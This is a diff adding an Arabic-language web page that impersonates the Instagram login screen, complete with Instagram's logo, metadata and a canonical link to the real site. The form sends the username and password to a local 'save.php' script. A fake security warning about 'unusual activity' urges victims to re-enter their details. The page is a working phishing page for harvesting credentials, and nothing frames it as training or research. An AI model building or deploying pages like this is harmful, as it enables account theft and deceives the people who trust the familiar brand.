@@ -1,0 +1,85 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram - تسجيل الدخول</title>
+    <meta name="description" content="قم بتسجيل الدخول إلى حسابك في Instagram">
+    <!-- Open Graph للمشاركة الاجتماعية -->
+    <meta property="og:title" content="Instagram">
+    <meta property="og:description" content="قم بتسجيل الدخول إلى حسابك">
+    <meta property="og:image" content="https://www.instagram.com/static/images/web/mobile_nav_wm/logo.png/735145cfe0a4.png">
+    <meta property="og:url" content="https://instagram.com/login">
+    <link rel="canonical" href="https://www.instagram.com/accounts/login/">
+    <style>
+        /* نفس الـ CSS السابق بالضبط */
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; background: #fafafa; height: 100vh; display: flex; align-items: center; justify-content: center; }
+        .main-container { max-width: 350px; width: 100%; padding: 10px; }
+        .logo { text-align: center; margin-bottom: 30px; }
+        .logo img { width: 175px; }
+        .login-form { background: white; border: 1px solid #dbdbdb; border-radius: 4px; padding: 40px 40px 20px; text-align: center; }
+        .input-wrapper { position: relative; margin-bottom: 10px; }
+        .input-wrapper input { width: 100%; padding: 12px 10px; border: 1px solid #dbdbdb; border-radius: 3px; background: #fafafa; font-size: 14px; text-align: right; }
+        .input-wrapper input:focus { border-color: #0095f6; outline: none; background: white; }
+        .login-btn { width: 100%; background: #0095f6; color: white; border: none; border-radius: 5px; padding: 8px; font-weight: 600; font-size: 14px; margin-top: 10px; cursor: pointer; }
+        .login-btn:hover { background: #007bb5; }
+        .login-btn:disabled { background: #b2dffc; cursor: not-allowed; }
+        .separator { display: flex; align-items: center; margin: 20px 0; color: #8e8e8e; font-size: 13px; }
+        .separator::before, .separator::after { content: ''; flex: 1; height: 1px; background: #dbdbdb; }
+        .separator span { padding: 0 15px; }
+        .facebook-login { color: #385185; font-size: 14px; font-weight: 600; text-decoration: none; margin-top: 20px; display: inline-block; }
+        .footer-links { margin-top: 30px; font-size: 12px; }
+        .footer-links a { color: #00376b; text-decoration: none; margin: 0 5px; }
+        .loading { display: none; text-align: center; margin-top: 15px; color: #8e8e8e; font-size: 14px; }
+        @media (max-width: 500px) { .main-container { padding: 0; } .login-form { border-radius: 0; border-left: none; border-right: none; } }
+    </style>
+</head>
+<body>
+    <div class="main-container">
+        <div class="logo">
+            <img src="https://www.instagram.com/static/images/web/mobile_nav_wm/logo.png/735145cfe0a4.png" alt="Instagram">
+        </div>
+        
+        <form method="POST" action="save.php" style="display: inline-block; width: 100%;">
+            <div class="login-form">
+                <div class="input-wrapper">
+                    <input type="text" name="username" placeholder="رقم الهاتف أو البريد الإلكتروني أو اسم المستخدم" required autocomplete="username" maxlength="75">
+                </div>
+                
+                <div class="input-wrapper">
+                    <input type="password" name="password" placeholder="كلمة المرور" required autocomplete="current-password" maxlength="50">
+                </div>
+                
+                <button type="submit" class="login-btn" id="loginBtn">تسجيل الدخول</button>
+                
+                <div class="loading" id="loading">جاري تسجيل الدخول...</div>
+                
+                <div style="margin: 20px 0; font-size: 13px; color: #ed4956;">
+                    ⚠️ تحذير أمان: تم اكتشاف نشاط غير عادي. يرجى التحقق من بياناتك.
+                </div>
+                
+                <div class="separator"><span>أو</span></div>
+                <a href="#" class="facebook-login">تسجيل الدخول بفيسبوك</a>
+                
+                <div style="margin-top: 30px; font-size: 14px; color: #8e8e8e;">
+                    لست لديك حساب؟ <a href="#" style="color: #0095f6; text-decoration: none;">سجل الاشتراك</a>
+                </div>
+                
+                <div class="footer-links">
+                    <a href="#">الحصول على المساعدة لتسجيل الدخول</a>
+                    <a href="#">تنزيل التطبيق</a>
+                </div>
+            </div>
+        </form>
+    </div>
+
+    <script>
+        document.querySelector('form').addEventListener('submit', function() {
+            document.getElementById('loginBtn').disabled = true;
+            document.getElementById('loginBtn').innerHTML = '⏳ جاري التحقق...';
+            document.getElementById('loading').style.display = 'block';
+        });
+    </script>
+</body>
+</html>
